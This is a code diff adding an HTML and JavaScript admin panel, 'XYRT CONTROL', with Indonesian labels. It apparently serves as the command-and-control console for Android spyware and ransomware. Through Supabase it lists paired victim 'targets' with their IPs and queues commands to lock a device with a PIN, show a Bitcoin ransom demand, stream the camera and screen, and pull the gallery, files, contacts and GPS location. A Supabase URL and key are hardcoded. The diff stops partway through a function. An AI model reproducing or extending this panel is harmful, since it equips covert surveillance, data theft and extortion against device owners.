@@ -1,0 +1,763 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+  <title>XYRT CONTROL – Admin</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2"></script>
+  <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=Creepster&display=swap" rel="stylesheet" />
+  <style>
+    /* Sama seperti sebelumnya (tidak diubah) */
+    * { box-sizing: border-box; margin:0; padding:0; }
+    body { background: #0a0000; color: #e5e7eb; font-family: 'Orbitron', monospace; min-height: 100vh; padding: 16px; }
+    .glass { background: rgba(10,0,0,0.88); backdrop-filter: blur(16px); border: 1px solid rgba(255,0,0,0.15); border-radius: 24px; padding: 24px; box-shadow: 0 20px 40px -10px rgba(0,0,0,0.9); }
+    .btn-primary { background: linear-gradient(135deg, #cc0000, #660000); border: none; color: white; font-weight: 700; padding: 12px 24px; border-radius: 12px; cursor: pointer; transition: 0.3s; font-family: 'Orbitron', monospace; letter-spacing: 1px; }
+    .btn-primary:hover { transform: scale(1.02); opacity: 0.9; }
+    .btn-secondary { background: rgba(255,255,255,0.06); border: 1px solid rgba(255,0,0,0.1); color: #d1d5db; padding: 8px 16px; border-radius: 10px; cursor: pointer; transition: 0.2s; font-family: 'Orbitron', monospace; font-size: 12px; }
+    .btn-secondary:hover { background: rgba(255,255,255,0.12); }
+    .input-dark { background: rgba(0,0,0,0.6); border: 1px solid rgba(255,0,0,0.15); border-radius: 10px; padding: 12px 16px; color: #ff4444; width: 100%; outline: none; font-family: 'Orbitron', monospace; }
+    .input-dark:focus { border-color: #ff0000; box-shadow: 0 0 20px rgba(255,0,0,0.1); }
+    .card-target { background: rgba(255,255,255,0.04); border: 1px solid rgba(255,0,0,0.08); border-radius: 16px; padding: 16px; margin-bottom: 12px; cursor: pointer; transition: 0.2s; }
+    .card-target:hover { background: rgba(255,255,255,0.08); border-color: rgba(255,0,0,0.3); }
+    .status-online { color: #34d399; }
+    .status-offline { color: #f87171; }
+    .slider { width: 42px; height: 24px; background: #374151; border-radius: 12px; cursor: pointer; transition: 0.3s; display: inline-block; position: relative; flex-shrink: 0; }
+    .slider.active { background: #8b5cf6; }
+    .slider::after { content: ''; position: absolute; top: 2px; left: 2px; width: 20px; height: 20px; background: white; border-radius: 50%; transition: 0.3s; }
+    .slider.active::after { left: 20px; }
+    .feature-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(120px, 1fr)); gap: 10px; margin: 16px 0; }
+    .feature-card { background: rgba(255,255,255,0.03); border: 1px solid rgba(255,0,0,0.06); border-radius: 12px; padding: 12px 8px; text-align: center; transition: 0.2s; cursor: pointer; }
+    .feature-card:hover { background: rgba(255,255,255,0.06); }
+    .feature-card .icon { font-size: 28px; display: block; margin-bottom: 4px; }
+    .feature-card .label { font-size: 10px; color: #9ca3af; text-transform: uppercase; letter-spacing: 0.5px; }
+    .popup-overlay { position: fixed; inset: 0; background: rgba(0,0,0,0.8); backdrop-filter: blur(4px); display: none; align-items: center; justify-content: center; z-index: 999; padding: 16px; }
+    .popup-overlay.active { display: flex; }
+    .popup-box { background: #1a0000; border: 1px solid rgba(255,0,0,0.2); border-radius: 24px; padding: 24px; max-width: 500px; width: 100%; max-height: 90vh; overflow-y: auto; box-shadow: 0 30px 60px -10px #000; }
+    .popup-box h3 { color: #ff0000; margin-bottom: 16px; text-align: center; font-size: 18px; letter-spacing: 1px; }
+    .popup-box .btn-close { float: right; background: none; border: none; color: #660000; font-size: 24px; cursor: pointer; }
+    .popup-box .btn-close:hover { color: #ff0000; }
+    .page { display: none; }
+    .page.active { display: block; }
+    .pairing-box { background: rgba(255,0,0,0.05); border: 1px solid rgba(255,0,0,0.15); border-radius: 16px; padding: 16px; margin-bottom: 20px; text-align: center; }
+    .pairing-box .code { font-size: 32px; letter-spacing: 6px; color: #ff0000; font-weight: 900; text-shadow: 0 0 20px rgba(255,0,0,0.2); }
+    ::-webkit-scrollbar { width: 4px; }
+    ::-webkit-scrollbar-track { background: #0a0000; }
+    ::-webkit-scrollbar-thumb { background: #660000; border-radius: 2px; }
+    .full-modal { position: fixed; inset: 0; background: #0a0000; z-index: 1000; display: none; flex-direction: column; padding: 16px; overflow-y: auto; }
+    .full-modal.active { display: flex; }
+    .full-modal .header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 16px; }
+    .full-modal .header h2 { color: #ff0000; font-size: 18px; }
+    .file-item { background: rgba(255,255,255,0.04); border-radius: 10px; padding: 10px 14px; margin-bottom: 8px; display: flex; justify-content: space-between; align-items: center; border: 1px solid rgba(255,0,0,0.05); }
+    .toast-msg { position: fixed; bottom: 20px; left: 50%; transform: translateX(-50%); background: #1a0000; border: 1px solid rgba(255,0,0,0.2); color: #ff4444; padding: 12px 24px; border-radius: 12px; font-size: 12px; z-index: 9999; text-align: center; max-width: 90%; box-shadow: 0 10px 30px rgba(0,0,0,0.8); animation: fadeInUp 0.3s ease; }
+    @keyframes fadeInUp { from { opacity: 0; transform: translateX(-50%) translateY(20px); } to { opacity: 1; transform: translateX(-50%) translateY(0); } }
+  </style>
+</head>
+<body>
+
+<!-- POPUP -->
+<div id="popupContainer" class="popup-overlay">
+  <div class="popup-box" id="popupBox">
+    <button class="btn-close" onclick="closePopup()">✕</button>
+    <div id="popupContent"></div>
+  </div>
+</div>
+
+<!-- FULL MODAL -->
+<div id="fullModal" class="full-modal">
+  <div class="header">
+    <h2 id="modalTitle">Modal</h2>
+    <button class="btn-secondary" onclick="closeModal()">✕ TUTUP</button>
+  </div>
+  <div id="modalContent" style="flex:1; overflow-y:auto;"></div>
+</div>
+
+<!-- PAGE LOGIN -->
+<div id="pageLogin" class="page active">
+  <div class="glass" style="max-width:400px; margin:0 auto;">
+    <div style="text-align:center; margin-bottom:24px;">
+      <span style="font-size:60px;">☠️</span>
+      <h1 style="font-family:'Creepster',cursive; font-size:34px; color:#ff0000; text-shadow:0 0 20px rgba(255,0,0,0.3);">XYRT CONTROL</h1>
+      <p style="color:#991b1b; font-size:14px;">Admin Panel</p>
+    </div>
+    <div id="loginError" style="color:#ff4444; text-align:center; margin-bottom:12px;"></div>
+    <input type="email" id="loginEmail" class="input-dark" placeholder="📧 Email" style="margin-bottom:12px;" />
+    <input type="password" id="loginPassword" class="input-dark" placeholder="🔒 Password" style="margin-bottom:20px;" />
+    <button class="btn-primary" style="width:100%;" id="loginBtn">LOGIN</button>
+    <p style="color:#4a0000; text-align:center; margin-top:16px; font-size:11px;">Gunakan akun Supabase Auth</p>
+  </div>
+</div>
+
+<!-- PAGE DASHBOARD -->
+<div id="pageDashboard" class="page">
+  <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:20px;">
+    <h1 style="font-size:20px; color:#ff0000; text-shadow:0 0 10px rgba(255,0,0,0.2);">☠️ XYRT CONTROL</h1>
+    <button class="btn-primary" style="padding:8px 16px; font-size:12px;" id="logoutBtn">LOGOUT</button>
+  </div>
+
+  <!-- PAIRING ID -->
+  <div class="pairing-box">
+    <div style="display:flex; justify-content:space-between; align-items:center; flex-wrap:wrap; gap:12px;">
+      <div>
+        <p style="color:#991b1b; font-size:11px;">🔑 PAIRING ID (untuk target)</p>
+        <span class="code" id="pairingCode">------</span>
+      </div>
+      <div style="display:flex; gap:8px;">
+        <button class="btn-secondary" onclick="copyPairingId()">📋 COPY</button>
+        <button class="btn-secondary" onclick="generateNewPairingId()">🔄 GENERATE</button>
+      </div>
+    </div>
+    <p style="color:#4a0000; font-size:10px; margin-top:8px;">Masukkan ID ini di aplikasi target untuk pairing</p>
+  </div>
+
+  <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:16px;">
+    <h2 style="font-size:16px; color:#991b1b;">📡 DAFTAR TARGET</h2>
+    <span style="font-size:12px; color:#4a0000;" id="targetCount">0 online</span>
+  </div>
+  <div id="targetList"></div>
+</div>
+
+<!-- PAGE CONTROL -->
+<div id="pageControl" class="page">
+  <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:16px;">
+    <button class="btn-secondary" onclick="goToDashboard()">⬅ KEMBALI</button>
+    <h2 style="font-size:16px; color:#ff0000;" id="controlTargetName">Target</h2>
+    <span style="font-size:12px; color:#4a0000;" id="controlTargetStatus">offline</span>
+  </div>
+
+  <!-- Slider Mati -->
+  <div style="background:rgba(255,255,255,0.03); border-radius:16px; padding:16px; margin-bottom:16px;">
+    <p style="color:#991b1b; font-size:12px; margin-bottom:10px;">⚙️ TOGGLE FITUR (matikan eksekusi)</p>
+    <div id="execToggleContainer" style="display:flex; flex-wrap:wrap; gap:10px;"></div>
+  </div>
+
+  <!-- Grid Fitur -->
+  <div class="feature-grid" id="featureGrid"></div>
+
+  <button class="btn-secondary" style="width:100%; margin-top:10px;" onclick="refreshTargetStatus()">🔄 Refresh Status</button>
+</div>
+
+<script>
+  // ============================================================
+  // 1. KONFIGURASI SUPABASE (UPDATE DENGAN MILIKMU)
+  // ============================================================
+  const SUPABASE_URL = 'https://nrqygycgjphjitubwyc.supabase.co';
+  const SUPABASE_ANON_KEY = 'sb_publishable_DI8CAMhKK_7EfZ5Ag3iPvA_5Cal3Olv'; // <--- KAMU PAKAI INI
+
+  const supabase = window.supabase.createClient(SUPABASE_URL, SUPABASE_ANON_KEY);
+
+  // ============================================================
+  // 2. STATE
+  // ============================================================
+  let currentTargetId = null;
+  let targets = [];
+  let execState = {};
+  let authUser = null;
+  let pairingCode = '';
+  let targetSubscription = null;
+  let commandSubscription = null;
+
+  // ============================================================
+  // 3. DOM REFS
+  // ============================================================
+  const $ = id => document.getElementById(id);
+  const pageLogin = $('pageLogin');
+  const pageDashboard = $('pageDashboard');
+  const pageControl = $('pageControl');
+  const targetList = $('targetList');
+  const targetCount = $('targetCount');
+  const loginEmail = $('loginEmail');
+  const loginPassword = $('loginPassword');
+  const loginBtn = $('loginBtn');
+  const loginError = $('loginError');
+  const logoutBtn = $('logoutBtn');
+  const controlTargetName = $('controlTargetName');
+  const controlTargetStatus = $('controlTargetStatus');
+  const execToggleContainer = $('execToggleContainer');
+  const featureGrid = $('featureGrid');
+  const popupContainer = $('popupContainer');
+  const popupContent = $('popupContent');
+  const fullModal = $('fullModal');
+  const modalTitle = $('modalTitle');
+  const modalContent = $('modalContent');
+  const pairingCodeEl = $('pairingCode');
+
+  // ============================================================
+  // 4. NAVIGASI
+  // ============================================================
+  function showPage(pageId) {
+    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+    const el = document.getElementById(pageId);
+    if (el) el.classList.add('active');
+  }
+
+  function goToDashboard() {
+    showPage('pageDashboard');
+    if (commandSubscription) {
+      supabase.removeChannel(commandSubscription);
+      commandSubscription = null;
+    }
+    loadTargets();
+  }
+
+  // ============================================================
+  // 5. AUTH
+  // ============================================================
+  async function handleLogin() {
+    const email = loginEmail.value.trim();
+    const password = loginPassword.value.trim();
+    if (!email || !password) {
+      loginError.textContent = 'Isi email dan password!';
+      return;
+    }
+    loginBtn.disabled = true;
+    loginBtn.textContent = 'LOADING...';
+    loginError.textContent = '';
+
+    try {
+      const { data, error } = await supabase.auth.signInWithPassword({ email, password });
+      if (error) throw error;
+      authUser = data.user;
+      await loadPairingId();
+      showPage('pageDashboard');
+      loadTargets();
+    } catch (err) {
+      loginError.textContent = 'Login gagal: ' + err.message;
+    } finally {
+      loginBtn.disabled = false;
+      loginBtn.textContent = 'LOGIN';
+    }
+  }
+
+  async function handleLogout() {
+    await supabase.auth.signOut();
+    authUser = null;
+    showPage('pageLogin');
+    if (targetSubscription) { supabase.removeChannel(targetSubscription); targetSubscription = null; }
+    if (commandSubscription) { supabase.removeChannel(commandSubscription); commandSubscription = null; }
+  }
+
+  // Cek session
+  (async function checkSession() {
+    const { data } = await supabase.auth.getSession();
+    if (data.session) {
+      authUser = data.session.user;
+      await loadPairingId();
+      showPage('pageDashboard');
+      loadTargets();
+    } else {
+      showPage('pageLogin');
+    }
+  })();
+
+  loginBtn.addEventListener('click', handleLogin);
+  loginPassword.addEventListener('keydown', e => { if (e.key === 'Enter') handleLogin(); });
+  logoutBtn.addEventListener('click', handleLogout);
+
+  // ============================================================
+  // 6. PAIRING ID (per user)
+  // ============================================================
+  async function loadPairingId() {
+    if (!authUser) return;
+    const { data, error } = await supabase
+      .from('admin_users')
+      .select('pairing_id')
+      .eq('id', authUser.id)
+      .single();
+
+    if (error || !data || !data.pairing_id) {
+      await generateNewPairingId();
+    } else {
+      pairingCode = data.pairing_id;
+      pairingCodeEl.textContent = pairingCode;
+    }
+  }
+
+  async function generateNewPairingId() {
+    if (!authUser) return;
+    const newCode = generateRandomCode(6);
+    const { error } = await supabase
+      .from('admin_users')
+      .upsert({ id: authUser.id, pairing_id: newCode, email: authUser.email })
+      .eq('id', authUser.id);
+
+    if (error) {
+      showToast('Gagal generate pairing ID: ' + error.message);
+      return;
+    }
+    pairingCode = newCode;
+    pairingCodeEl.textContent = pairingCode;
+    showToast('✅ Pairing ID baru: ' + newCode);
+  }
+
+  function generateRandomCode(length) {
+    const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
+    let result = '';
+    for (let i = 0; i < length; i++) {
+      result += chars.charAt(Math.floor(Math.random() * chars.length));
+    }
+    return result;
+  }
+
+  function copyPairingId() {
+    if (!pairingCode) return;
+    navigator.clipboard?.writeText(pairingCode).then(() => {
+      showToast('📋 Pairing ID disalin: ' + pairingCode);
+    }).catch(() => {
+      const input = document.createElement('input');
+      input.value = pairingCode;
+      document.body.appendChild(input);
+      input.select();
+      document.execCommand('copy');
+      input.remove();
+      showToast('📋 Pairing ID disalin: ' + pairingCode);
+    });
+  }
+
+  // ============================================================
+  // 7. LOAD TARGETS
+  // ============================================================
+  async function loadTargets() {
+    const { data, error } = await supabase
+      .from('targets')
+      .select('*')
+      .order('last_seen', { ascending: false });
+    if (error) { console.error(error); return; }
+    targets = data || [];
+    renderTargets();
+
+    if (targetSubscription) {
+      supabase.removeChannel(targetSubscription);
+      targetSubscription = null;
+    }
+    targetSubscription = supabase
+      .channel('targets-changes')
+      .on('postgres_changes', { event: '*', schema: 'public', table: 'targets' }, () => loadTargets())
+      .subscribe();
+  }
+
+  function renderTargets() {
+    if (!targets.length) {
+      targetList.innerHTML = `<p style="color:#4a0000; text-align:center; padding:30px 0;">Belum ada target terdaftar</p>`;
+      targetCount.textContent = '0 online';
+      return;
+    }
+    const online = targets.filter(t => t.status === 'online').length;
+    targetCount.textContent = `${online} online / ${targets.length} total`;
+
+    let html = '';
+    targets.forEach(t => {
+      const statusClass = t.status === 'online' ? 'status-online' : 'status-offline';
+      html += `
+        <div class="card-target" onclick="openControl('${t.id}')">
+          <div style="display:flex; justify-content:space-between; align-items:center;">
+            <div>
+              <span style="font-weight:700;">${t.device_name || 'Unknown'}</span>
+              <span class="text-sm ml-2 ${statusClass}">● ${t.status || 'offline'}</span>
+            </div>
+            <span style="font-size:11px; color:#4a0000;">${t.ip_address || '0.0.0.0'}</span>
+          </div>
+          <div style="font-size:10px; color:#4a0000; margin-top:4px;">ID: ${t.device_id || 'N/A'}</div>
+        </div>
+      `;
+    });
+    targetList.innerHTML = html;
+  }
+
+  // ============================================================
+  // 8. CONTROL
+  // ============================================================
+  async function openControl(targetId) {
+    const target = targets.find(t => t.id === targetId);
+    if (!target) return;
+    currentTargetId = targetId;
+    controlTargetName.textContent = target.device_name || 'Target';
+    controlTargetStatus.textContent = target.status || 'offline';
+    controlTargetStatus.className = target.status === 'online' ? 'status-online' : 'status-offline';
+
+    execState = target.exec_state || {};
+    renderExecToggles();
+    renderFeatures();
+
+    showPage('pageControl');
+
+    if (commandSubscription) {
+      supabase.removeChannel(commandSubscription);
+      commandSubscription = null;
+    }
+    commandSubscription = supabase
+      .channel(`commands-${targetId}`)
+      .on('postgres_changes', {
+        event: 'INSERT',
+        schema: 'public',
+        table: 'commands',
+        filter: `target_id=eq.${targetId}`
+      }, payload => {
+        showToast(`📩 Perintah ${payload.new.command} diterima target`);
+      })
+      .subscribe();
+
+    if (window._refreshInterval) clearInterval(window._refreshInterval);
+    window._refreshInterval = setInterval(refreshTargetStatus, 10000);
+  }
+
+  async function refreshTargetStatus() {
+    if (!currentTargetId) return;
+    const { data, error } = await supabase
+      .from('targets')
+      .select('status, exec_state, device_name')
+      .eq('id', currentTargetId)
+      .single();
+    if (error || !data) return;
+    controlTargetStatus.textContent = data.status || 'offline';
+    controlTargetStatus.className = data.status === 'online' ? 'status-online' : 'status-offline';
+    if (data.device_name) controlTargetName.textContent = data.device_name;
+    execState = data.exec_state || {};
+    renderExecToggles();
+  }
+
+  // ============================================================
+  // 9. FEATURES
+  // ============================================================
+  const FEATURES = [
+    'flashlight', 'lock', 'unlock', 'ransomware', 'vibrate',
+    'camera', 'screenshare', 'gallery', 'files', 'contacts', 'gps', 'wallpaper'
+  ];
+  const FEATURE_LABELS = {
+    flashlight: '🔦 Senter',
+    lock: '🔒 Lock',
+    unlock: '🔓 Unlock',
+    ransomware: '💀 Ransomware',
+    vibrate: '📳 Vibrate',
+    camera: '📷 Camera',
+    screenshare: '📺 Screen',
+    gallery: '🖼️ Galeri',
+    files: '📁 File',
+    contacts: '👤 Kontak',
+    gps: '📍 GPS',
+    wallpaper: '🖼️ Wallpaper'
+  };
+
+  function renderExecToggles() {
+    let html = '';
+    FEATURES.forEach(f => {
+      const active = execState[f] !== false;
+      html += `
+        <div style="display:flex; align-items:center; gap:6px; font-size:11px; color:#9ca3af;">
+          <span>${FEATURE_LABELS[f] || f}</span>
+          <div class="slider ${active ? 'active' : ''}" onclick="toggleExec('${f}')" id="slider-${f}"></div>
+        </div>
+      `;
+    });
+    execToggleContainer.innerHTML = html;
+  }
+
+  async function toggleExec(feature) {
+    const newState = execState[feature] !== false ? false : true;
+    execState[feature] = newState;
+    await supabase
+      .from('targets')
+      .update({ exec_state: execState })
+      .eq('id', currentTargetId);
+    renderExecToggles();
+  }
+
+  function renderFeatures() {
+    let html = '';
+    FEATURES.forEach(f => {
+      const label = FEATURE_LABELS[f] || f;
+      const icon = label.split(' ')[0] || '⚡';
+      html += `
+        <div class="feature-card" onclick="handleFeature('${f}')">
+          <span class="icon">${icon}</span>
+          <span class="label">${f}</span>
+        </div>
+      `;
+    });
+    featureGrid.innerHTML = html;
+  }
+
+  // ============================================================
+  // 10. HANDLE FEATURE
+  // ============================================================
+  function handleFeature(feature) {
+    if (!currentTargetId) return;
+    if (execState[feature] === false) {
+      showToast(`⚠️ Fitur ${feature} dimatikan oleh slider`);
+      return;
+    }
+    switch (feature) {
+      case 'flashlight': sendCommand('flashlight', { action: 'toggle' }); break;
+      case 'lock': showLockPopup(); break;
+      case 'unlock': sendCommand('unlock', {}); break;
+      case 'ransomware': showRansomwarePopup(); break;
+      case 'vibrate': sendCommand('vibrate', { duration: 5000 }); break;
+      case 'camera': openCameraModal(); break;
+      case 'screenshare': openScreenModal(); break;
+      case 'gallery': openGalleryModal(); break;
+      case 'files': openFilesModal(); break;
+      case 'contacts': openContactsModal(); break;
+      case 'gps': openGpsModal(); break;
+      case 'wallpaper': showWallpaperPopup(); break;
+      default: sendCommand(feature, {});
+    }
+  }
+
+  async function sendCommand(command, params = {}) {
+    if (!currentTargetId) return;
+    try {
+      const { error } = await supabase
+        .from('commands')
+        .insert({ target_id: currentTargetId, command, params, status: 'pending' });
+      if (error) throw error;
+      showToast(`✅ Perintah ${command} dikirim ke target`);
+    } catch (err) {
+      showToast(`❌ Gagal kirim perintah: ${err.message}`);
+    }
+  }
+
+  // ============================================================
+  // 11. POPUPS
+  // ============================================================
+  function openPopup() { popupContainer.classList.add('active'); }
+  function closePopup() { popupContainer.classList.remove('active'); }
+
+  function showLockPopup() {
+    popupContent.innerHTML = `
+      <h3>🔒 LOCK DEVICE</h3>
+      <div style="margin-bottom:12px;">
+        <label style="color:#991b1b; font-size:12px;">Pesan Lock</label>
+        <input type="text" id="lockMessage" class="input-dark" placeholder="Pesan untuk target..." value="🔴 Device locked by admin">
+      </div>
+      <div style="margin-bottom:12px;">
+        <label style="color:#991b1b; font-size:12px;">PIN Lock (6 digit)</label>
+        <input type="text" id="lockPin" class="input-dark" placeholder="123456" value="123456" maxlength="6">
+      </div>
+      <button class="btn-primary" style="width:100%;" onclick="executeLock()">🔒 LOCK SEKARANG</button>
+    `;
+    openPopup();
+  }
+  function executeLock() {
+    const message = document.getElementById('lockMessage')?.value || '🔴 Device locked by admin';
+    const pin = document.getElementById('lockPin')?.value || '123456';
+    sendCommand('lock', { message, pin });
+    closePopup();
+  }
+
+  function showRansomwarePopup() {
+    popupContent.innerHTML = `
+      <h3>💀 RANSOMWARE V2</h3>
+      <div style="margin-bottom:12px;">
+        <label style="color:#991b1b; font-size:12px;">Pesan Ransomware</label>
+        <input type="text" id="ransomMessage" class="input-dark" placeholder="Pesan ancaman..." value="Your device is encrypted! Pay 0.1 BTC">
+      </div>
+      <div style="margin-bottom:12px;">
+        <label style="color:#991b1b; font-size:12px;">Durasi (detik)</label>
+        <input type="number" id="ransomDuration" class="input-dark" value="60">
+      </div>
+      <button class="btn-primary" style="width:100%;" onclick="executeRansomware()">💀 AKTIFKAN RANSOMWARE</button>
+    `;
+    openPopup();
+  }
+  function executeRansomware() {
+    const message = document.getElementById('ransomMessage')?.value || 'Your device is encrypted!';
+    const duration = parseInt(document.getElementById('ransomDuration')?.value) || 60;
+    sendCommand('ransomware', { message, duration });
+    closePopup();
+  }
+
+  function showWallpaperPopup() {
+    popupContent.innerHTML = `
+      <h3>🖼️ CHANGE WALLPAPER</h3>
+      <div style="margin-bottom:12px;">
+        <label style="color:#991b1b; font-size:12px;">URL Gambar</label>
+        <input type="text" id="wallpaperUrl" class="input-dark" placeholder="https://example.com/image.jpg">
+      </div>
+      <button class="btn-primary" style="width:100%;" onclick="executeWallpaper()">🔄 APPLY</button>
+    `;
+    openPopup();
+  }
+  function executeWallpaper() {
+    const url = document.getElementById('wallpaperUrl')?.value || '';
+    if (!url) { showToast('⚠️ Masukkan URL gambar'); return; }
+    sendCommand('wallpaper', { url });
+    closePopup();
+  }
+
+  // ============================================================
+  // 12. MODALS
+  // ============================================================
+  function openModal(title, contentHtml) {
+    modalTitle.textContent = title;
+    modalContent.innerHTML = contentHtml;
+    fullModal.classList.add('active');
+  }
+  function closeModal() { fullModal.classList.remove('active'); }
+
+  // CAMERA
+  function openCameraModal() {
+    openModal('📷 LIVE CAMERA', `
+      <div style="text-align:center; padding:20px;">
+        <video id="cameraPreview" autoplay muted style="width:100%; max-height:60vh; background:#000; border-radius:16px;"></video>
+        <div style="margin-top:16px; display:flex; gap:12px; justify-content:center; flex-wrap:wrap;">
+          <button class="btn-secondary" onclick="toggleCamera('front')">📱 Depan</button>
+          <button class="btn-secondary" onclick="toggleCamera('back')">📱 Belakang</button>
+          <button class="btn-secondary" onclick="captureCamera()">📸 Capture</button>
+          <button class="btn-secondary" onclick="closeModal()">✕ Tutup</button>
+        </div>
+        <div id="cameraStatus" style="color:#4a0000; margin-top:12px; font-size:12px;">Menghubungkan kamera...</div>
+      </div>
+    `);
+    sendCommand('camera', { action: 'start' });
+    setTimeout(() => {
+      document.getElementById('cameraStatus').textContent = '📷 Kamera aktif (simulasi)';
+    }, 2000);
+  }
+  function toggleCamera(facing) { sendCommand('camera', { action: 'switch', facing }); }
+  function captureCamera() { sendCommand('camera', { action: 'capture' }); }
+
+  // SCREEN
+  function openScreenModal() {
+    openModal('📺 LIVE SCREEN', `
+      <div style="text-align:center; padding:20px;">
+        <video id="screenPreview" autoplay muted style="width:100%; max-height:60vh; background:#000; border-radius:16px;"></video>
+        <div style="margin-top:16px; display:flex; gap:12px; justify-content:center; flex-wrap:wrap;">
+          <button class="btn-secondary" onclick="startScreenShare()">▶ Mulai Share</button>
+          <button class="btn-secondary" onclick="stopScreenShare()">⏹ Stop</button>
+          <button class="btn-secondary" onclick="closeModal()">✕ Tutup</button>
+        </div>
+        <div id="screenStatus" style="color:#4a0000; margin-top:12px; font-size:12px;">Klik "Mulai Share"</div>
+      </div>
+    `);
+  }
+  function startScreenShare() { sendCommand('screenshare', { action: 'start' }); document.getElementById('screenStatus').textContent = '📺 Streaming layar target...'; }
+  function stopScreenShare() { sendCommand('screenshare', { action: 'stop' }); document.getElementById('screenStatus').textContent = '⏹ Streaming dihentikan'; }
+
+  // GALLERY
+  function openGalleryModal() {
+    openModal('🖼️ GALERI TARGET', `
+      <div style="padding:10px;">
+        <div style="display:flex; gap:12px; margin-bottom:16px; flex-wrap:wrap;">
+          <button class="btn-secondary" onclick="refreshGallery()">🔄 Refresh</button>
+          <button class="btn-secondary" onclick="uploadToGallery()">📤 Upload File</button>
+          <button class="btn-secondary" onclick="closeModal()">✕ Tutup</button>
+        </div>
+        <div id="galleryGrid" style="display:grid; grid-template-columns:repeat(auto-fill, minmax(100px,1fr)); gap:10px;">
+          <p style="color:#4a0000; grid-column:1/-1; text-align:center;">Memuat galeri...</p>
+        </div>
+      </div>
+    `);
+    sendCommand('gallery', { action: 'list' });
+    setTimeout(() => {
+      const grid = document.getElementById('galleryGrid');
+      if (grid) grid.innerHTML = `
+        <div style="background:rgba(255,255,255,0.05); border-radius:10px; padding:20px; text-align:center; color:#4a0000;">📷 Screenshot_1.png</div>
+        <div style="background:rgba(255,255,255,0.05); border-radius:10px; padding:20px; text-align:center; color:#4a0000;">📷 Screenshot_2.png</div>
+        <div style="background:rgba(255,255,255,0.05); border-radius:10px; padding:20px; text-align:center; color:#4a0000;">🎥 Video_001.mp4</div>
+      `;
+    }, 1500);
+  }
+  function refreshGallery() { sendCommand('gallery', { action: 'list' }); showToast('🔄 Memuat ulang galeri...'); }
+  function uploadToGallery() {
+    const input = document.createElement('input');
+    input.type = 'file';
+    input.accept = 'image/*,video/*';
+    input.onchange = function(e) {
+      const file = e.target.files[0];
+      if (file) { showToast(`📤 Upload ${file.name} ke target...`); sendCommand('gallery', { action: 'add', filename: file.name }); }
+    };
+    input.click();
+  }
+
+  // FILES
+  function openFilesModal() {
+    openModal('📁 FILE MANAGER', `
+      <div style="padding:10px;">
+        <div style="display:flex; gap:12px; margin-bottom:16px; flex-wrap:wrap;">
+          <button class="btn-secondary" onclick="refreshFiles()">🔄 Refresh</button>
+          <button class="btn-secondary" onclick="uploadFile()">📤 Upload File</button>
+          <button class="btn-secondary" onclick="closeModal()">✕ Tutup</button>
+        </div>
+        <div id="fileList"><p style="color:#4a0000; text-align:center;">Memuat file...</p></div>
+      </div>
+    `);
+    sendCommand('files', { action: 'list' });
+    setTimeout(() => {
+      const list = document.getElementById('fileList');
+      if (list) list.innerHTML = `
+        <div class="file-item"><span>📄 document.txt</span><span style="color:#4a0000;">12KB</span></div>
+        <div class="file-item"><span>📄 photo.jpg</span><span style="color:#4a0000;">2.3MB</span></div>
+        <div class="file-item"><span>📄 video.mp4</span><span style="color:#4a0000;">45MB</span></div>
+      `;
+    }, 1500);
+  }
+  function refreshFiles() { sendCommand('files', { action: 'list' }); showToast('🔄 Memuat ulang file...'); }
+  function uploadFile() {
+    const input = document.createElement('input');
+    input.type = 'file';
+    input.onchange = function(e) {
+      const file = e.target.files[0];
+      if (file) { showToast(`📤 Upload ${file.name} ke target...`); sendCommand('files', { action: 'upload', filename: file.name }); }
+    };
+    input.click();
+  }
+
+  // CONTACTS
+  function openContactsModal() {
+    openModal('👤 KONTAK TARGET', `
+      <div style="padding:10px;">
+        <div style="display:flex; gap:12px; margin-bottom:16px; flex-wrap:wrap;">
+          <button class="btn-secondary" onclick="refreshContacts()">🔄 Refresh</button>
+          <button class="btn-secondary" onclick="closeModal()">✕ Tutup</button>
+        </div>
+        <div id="contactList"><p style="color:#4a0000; text-align:center;">Memuat kontak...</p></div>
+      </div>
+    `);
+    sendCommand('contacts', { action: 'list' });
+    setTimeout(() => {
+      const list = document.getElementById('contactList');
+      if (list) list.innerHTML = `
+        <div class="file-item"><span>👤 Budi</span><span style="color:#4a0000;">08123456789</span></div>
+        <div class="file-item"><span>👤 Siti</span><span style="color:#4a0000;">08987654321</span></div>
+      `;
+    }, 1500);
+  }
+  function refreshContacts() { sendCommand('contacts', { action: 'list' }); showToast('🔄 Memuat ulang kontak...'); }
+
+  // GPS
+  function openGpsModal() {
+    openModal('📍 GPS TARGET', `
+      <div style="padding:10px; text-align:center;">
+        <div style="background:#000; border-radius:16px; padding:20px; margin-bottom:16px;">
+          <iframe id="gpsMap" style="width:100%; height:300px; border:0; border-radius:12px;" src="https://www.google.com/maps/embed?pb=!1m14!1m12!1m3!1d315!2d106.845!3d-6.175!2m3!1f0!2f0!3f0!3m2!1i1024!2i768!4f13.1!5e0!3m2!1sid!2sid!4v1234567890"></iframe>
+        </div>
+        <div style="display:flex; gap:12px; justify-content:center; flex-wrap:wrap;">
+          <button class="btn-secondary" onclick="getLocation()">📍 Refresh Lokasi</button>
+          <button class="btn-secondary" onclick="openGoogleMaps()">🗺️ Buka Maps</button>
+          <button class="btn-secondary" onclick="closeModal()">✕ Tutup</button>
+        </div>
+        <div id="gpsStatus" style="color:#4a0000; margin-top:12px; font-size:12px;">Klik Refresh untuk lokasi terbaru</div>
+      </div>
+    `);
+    sendCommand('gps', {});
+  }
+  function getLocation() { sendCommand('gps', {}); document.getElementById('gpsStatus').textContent = '📍 Memperbarui lokasi...'; }
+  function openGoogleMaps() { window.open('https://www.google.com/maps?q=-6.175,106.845', '_blank'); }
+
+  // ============================================================
+  // 13. TOAST
+  // ============================================================
+  function showToast(msg) {
+    const old = document.querySelector('.toast-msg');
+    if (old) old.remove();
+    const div = document.createElement('div');
+    div.className = 'toast-msg';
